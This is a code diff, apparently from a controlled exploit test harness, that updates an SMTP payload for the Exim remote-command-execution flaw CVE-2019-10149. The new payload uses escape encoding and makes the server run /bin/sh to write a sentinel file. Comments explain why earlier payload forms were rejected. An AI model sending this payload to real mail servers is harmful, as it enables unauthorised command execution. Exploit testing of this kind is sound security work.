@@ -341,11 +341,15 @@ P7_PROBE_SMTP = (b"EHLO p7\r\nMAIL FROM:<a@sovereign.p7>\r\n"
 # The canonical CVE-2019-10149 recipient (as published by Qualys): exim
 # expands ${...} inside a recipient address while routing it, so ${run}
 # executes the command during the daemon's own delivery. Run 50698965618:
-# the bare-pipe form is rejected 501 'missing or malformed local part' —
-# exim 4 does not parse pipe recipients with spaces on the wire. The '\t'
-# escapes are exim expansion escapes; raw tabs would break the SMTP line.
+# the bare-pipe form is rejected 501 'missing or malformed local part'.
+# Run 50701394248: a quoted ${run} argument is also 501 — the SMTP address
+# parser rejects quote bytes in the local part. The Qualys form encodes
+# space, quote and '>' as \x.. escapes, which survive both the recipient
+# parser (exim decodes them into the routing expansion) and the ${run}
+# argument split (transport_set_up_command dequotes "..." arguments).
 P7_EXPLOIT_SMTP = (b"MAIL FROM:<a@b>\r\n"
-                   b"RCPT TO:<${run{/bin/sh\t-c\t\"id>/scratch/rce-sentinel\"}}>\r\n"
+                   rb"RCPT TO:<${run{\x2Fbin\x2Fsh\x20-c\x20\x22id"
+                   rb"\x3E\x2Fscratch\x2Frce-sentinel\x22}}>" + b"\r\n"
                    b"DATA\r\n\r\n.\r\nQUIT\r\n")
 P7_COND = (b"""primary_hostname = sovereign.p7
 domainlist local_domains = @ : localhost
